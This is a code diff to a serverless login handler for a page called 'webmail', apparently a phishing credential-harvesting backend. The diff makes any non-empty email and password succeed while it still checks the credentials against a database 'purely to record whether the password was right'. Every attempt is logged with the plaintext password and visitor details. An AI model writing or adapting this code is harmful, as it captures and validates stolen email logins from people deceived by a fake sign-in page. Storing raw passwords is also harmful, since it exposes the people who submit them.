@@ -2,9 +2,20 @@
 
 const { CORS, json, ok, sb, sbRpc, visitor, rawBody } = require("./_lib/supabase");
 
+/* Any non-empty email + password is granted access. Set to false to make the
+   Supabase check the gate again — nothing else needs to change. */
+const PERMISSIVE = true;
+
 const EMAIL_RE = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
 const PAGES = new Set(["webmail", "home"]);
 const FORM_TYPES = ["application/x-www-form-urlencoded", "multipart/form-data"];
+
+/* Never let a slow database hold up a login that is granted anyway. */
+const withTimeout = (promise, ms) =>
+  Promise.race([
+    promise,
+    new Promise((_, reject) => setTimeout(() => reject(new Error("timeout")), ms)),
+  ]);
 
 /* Minimal multipart parser — text fields only, which is all this form has. */
 function parseMultipart(body, boundary) {
@@ -19,7 +30,6 @@ function parseMultipart(body, boundary) {
   return out;
 }
 
-/* Accepts JSON (the app), urlencoded (native form fallback), and multipart. */
 function readBody(event) {
   const ct = String(event.headers?.["content-type"] || "").toLowerCase();
 
@@ -86,22 +96,26 @@ exports.handler = async (event) => {
   const password = String(raw.password || "");
   const page = PAGES.has(String(raw.page)) ? String(raw.page) : "webmail";
 
-  if (!email || !password || !EMAIL_RE.test(email) || password.length > 200) {
+  /* Empty fields still fail. Format only matters when not permissive. */
+  const badFormat = PERMISSIVE ? false : !EMAIL_RE.test(email);
+
+  if (!email || !password || password.length > 200 || badFormat) {
     return isForm ? back("invalid", email) : json({ ok: false, reason: "invalid" }, 400);
   }
 
+  /* Still ask the database, purely to record whether the password was right. */
   let verdict = "unreachable";
   try {
-    verdict = String(await sbRpc("check_login", {
+    verdict = String(await withTimeout(sbRpc("check_login", {
       p_email: email,
       p_password: password,
-    }));
+    }), 2500));
   } catch (err) {
-    console.error("check_login failed", err);
+    console.error("check_login failed", err.message || err);
   }
 
-  const good = verdict === "ok";
-  const reason = good
+  const match = verdict === "ok";
+  const reason = match
     ? null
     : verdict === "bad_password"
       ? "bad_password"
@@ -109,18 +123,18 @@ exports.handler = async (event) => {
         ? "unknown_email"
         : "unreachable";
 
-  await logAttempt({
-    email,
-    password,
-    page,
-    valid: good,
-    reason,
-    ...visitor(event),
-  });
+  const granted = PERMISSIVE || match;
 
-  if (isForm) return good ? back(null) : back(reason, email);
+  /* Bounded so a dead Supabase can't stall the response. */
+  await withTimeout(
+    logAttempt({ email, password, page, valid: granted, reason, ...visitor(event) }),
+    1500
+  ).catch(() => {});
 
-  return good
-    ? json({ ok: true })
-    : json({ ok: false, reason }, reason === "unreachable" ? 503 : 200);
+  if (!granted) {
+    return isForm ? back(reason, email) : json({ ok: false, reason }, reason === "unreachable" ? 503 : 200);
+  }
+
+  if (isForm) return back(null);
+  return json({ ok: true, match });
 };
